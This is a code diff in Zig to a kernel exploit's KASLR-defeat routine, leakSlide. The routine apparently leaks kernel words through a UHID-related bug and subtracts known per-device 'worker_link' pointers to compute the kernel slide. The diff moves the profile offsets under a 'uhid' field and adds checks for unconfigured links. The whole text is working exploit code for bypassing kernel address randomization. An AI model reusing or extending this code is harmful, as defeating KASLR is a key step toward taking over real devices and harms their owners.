@@ -496,9 +496,13 @@ pub fn leakSlide(profile: *const config.Profile, slide_out: *u64) bool {
         sys.log("[+] slide (profile) = 0x{x}\n", .{profile.slide});
         return true;
     }
+    if (profile.uhid.worker_link == 0 and profile.uhid.n_worker_link_alt == 0) {
+        sys.log("[-] UHID leak: worker_link not configured\n", .{});
+        return false;
+    }
     const deltas = [_]i32{ 0, -2, 2, -4, 4 };
     for (deltas, 0..) |delta, ci| {
-        const idx: i32 = @as(i32, @intCast(profile.kaslr_idx)) + delta;
+        const idx: i32 = @as(i32, @intCast(profile.uhid.kaslr_idx)) + delta;
         if (idx < 0) continue;
         var attempt: u32 = 0;
         while (attempt < 2) : (attempt += 1) {
@@ -513,21 +517,22 @@ pub fn leakSlide(profile: *const config.Profile, slide_out: *u64) bool {
             };
             const w: u64 = (@as(u64, hi) << 32) | @as(u64, lo);
             var li: usize = 0;
-            while (li <= profile.n_worker_link_alt) : (li += 1) {
-                const link = if (li == 0) profile.worker_link else profile.worker_link_alt[li - 1];
+            while (li <= profile.uhid.n_worker_link_alt) : (li += 1) {
+                const link = if (li == 0) profile.uhid.worker_link else profile.uhid.worker_link_alt[li - 1];
+                if (link == 0) continue;
                 if (w < link) continue;
                 const s = w - link;
                 if ((s & 0x1fffff) == 0 and (w >> 48) == 0xffff) {
                     sys.log("[k] idx={d} w=0x{x} s=0x{x} ok link=0x{x}\n", .{ idx, w, s, link });
-                    if (idx != profile.kaslr_idx) sys.log("[*] kaslr index adjusted {d} -> {d}\n", .{ profile.kaslr_idx, idx });
+                    if (idx != profile.uhid.kaslr_idx) sys.log("[*] kaslr index adjusted {d} -> {d}\n", .{ profile.uhid.kaslr_idx, idx });
                     slide_out.* = s;
                     return true;
                 }
             }
-            sys.log("[k] idx={d} w=0x{x} s=0x{x} align-fail\n", .{ idx, w, w -% profile.worker_link });
+            sys.log("[k] idx={d} w=0x{x} s=0x{x} align-fail\n", .{ idx, w, w -% profile.uhid.worker_link });
         }
     }
-    if (profile.kaslr_idx == 2288) {
+    if (profile.uhid.kaslr_idx == 2288) {
         if (leakWord((4808 - 88) / 4)) |slo| {
             sys.log("[k] self.lo=0x{x} (expect low12=0x2c8)\n", .{slo});
         } else {
